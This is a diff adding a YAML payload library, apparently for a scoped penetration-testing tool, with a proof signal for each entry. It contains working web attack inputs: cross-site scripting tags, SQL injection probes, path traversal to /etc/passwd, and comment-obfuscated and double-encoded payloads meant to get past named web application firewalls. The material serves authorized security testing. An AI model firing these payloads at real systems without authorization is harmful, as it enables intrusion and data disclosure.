@@ -1,0 +1,84 @@
+# Payload library: the payload, the signal that shows it worked, and when it applies.
+#
+# Every entry carries its own proof condition: a signal in the response. A payload that fires but
+# cannot show its signal is recorded as having proved nothing, not as a finding.
+#
+# Nothing here is sent outside the signed scope: the runner asks the scope gate before it builds a
+# request, and a refusal is written to the audit chain as its own event.
+#
+# No entry may mark itself destructive. `lint()` refuses such an entry outright, because a payload
+# that can delete data is a liability to the person who authorized the test.
+
+domain: web
+version: 1
+source: "Saqr AI payload library, written here from the technique each entry states"
+
+entries:
+  - id: web-xss-001
+    domain: web
+    title: Reflected script tag in a query parameter
+    technique: >
+      Send a script tag through a reflected parameter and look for the same tag in the response body
+      unencoded, which is the condition a reflected cross-site scripting report needs.
+    payload: "<script>alert('SQR')</script>"
+    parameter: q
+    signal: {kind: regex, part: body, value: "<script>alert\\('SQR'\\)</script>"}
+    notes: "if the response encodes the tag the signal is absent and nothing is claimed"
+
+  - id: web-xss-002
+    domain: web
+    title: Attribute-context break out
+    technique: >
+      Close a double-quoted attribute and add an image with an error handler, then look for the
+      handler unencoded in the response, which shows the parameter is reflected into markup.
+    payload: '"><img src=x onerror=alert(1)>'
+    parameter: q
+    signal: {kind: word, part: body, value: "onerror=alert(1)"}
+
+  - id: web-sqli-001
+    domain: web
+    title: Single quote to provoke a database error
+    technique: >
+      Send a single quote in a parameter the server passes to a query and look for a database error
+      signature in the body, which is the smallest signal that the value reached a query.
+    payload: "'"
+    parameter: q
+    signal: {kind: regex, part: body, value: "(SQL syntax|SQLSTATE|mysql_fetch|ORA-[0-9]{5}|unterminated quoted string)"}
+
+  - id: web-traversal-001
+    domain: web
+    title: Path traversal to the password file
+    technique: >
+      Send a traversal sequence to a parameter that names a file and look for the password file's
+      own first field in the response, which shows the path left the served directory.
+    payload: "../../../../etc/passwd"
+    parameter: file
+    signal: {kind: regex, part: body, value: "root:[^:]*:0:0:"}
+    notes: "reading a file is the signal; nothing is written or executed"
+
+  - id: waf-cf-001
+    domain: waf
+    title: Comment-obfuscated SQL keywords for a filtering proxy
+    technique: >
+      Replace the spaces in a SQL keyword sequence with block comments, which a proxy that matches on
+      "UNION SELECT" as a literal does not see while the database still parses it, then look for a
+      database error or a result row as the signal.
+    payload: "'/**/UNION/**/SELECT/**/NULL,NULL--"
+    parameter: q
+    signal: {kind: regex, part: body, value: "(SQL syntax|SQLSTATE|different number of columns)"}
+    selector: {waf: [cloudflare, akamai, imperva]}
+    notes: >
+      the selector is a hint for the planner; the signal is what decides. The payload being echoed
+      back is not a signal: a reflected keyword shows the request arrived, not that a database
+      parsed it, so the pattern matches a database error and nothing else.
+
+  - id: waf-cf-002
+    domain: waf
+    title: Double-encoded traversal for a proxy that decodes once
+    technique: >
+      Percent-encode the traversal sequence twice, so a proxy that decodes one layer passes the
+      single-encoded form to the origin, and look for the password file in the response body.
+    payload: "%252e%252e%252f%252e%252e%252f%252e%252e%252fetc%252fpasswd"
+    parameter: file
+    signal: {kind: regex, part: body, value: "root:[^:]*:0:0:"}
+    selector: {waf: [cloudflare]}
